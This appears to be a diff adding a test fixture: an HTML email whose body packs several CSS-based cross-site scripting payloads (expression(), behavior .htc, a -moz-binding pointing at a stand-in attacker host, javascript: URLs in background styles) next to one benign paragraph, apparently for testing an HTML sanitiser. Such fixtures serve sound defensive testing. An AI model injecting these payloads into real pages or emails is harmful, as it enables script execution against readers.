@@ -1,0 +1,10 @@
+From: Alice Example <alice@example.test>
+To: Bob Example <bob@example.test>
+Date: Tue, 01 Dec 2026 10:00:00 +0100
+MIME-Version: 1.0
+Message-ID: <html-css-expression@corpus.example.test>
+Subject: CSS expressions
+Content-Type: text/html; charset=utf-8
+Content-Transfer-Encoding: 8bit
+
+<div style="width: expression(alert(1))">e</div><div style="behavior: url(x.htc)">b</div><div style="-moz-binding: url(http://evil.example.test/x.xml#xss)">m</div><div style="background:url(javascript:alert(2))">u</div><div style="background-image: url(&quot;javascript:alert(3)&quot;)">q</div><p style="color: red; font-size: 14px">fine</p>
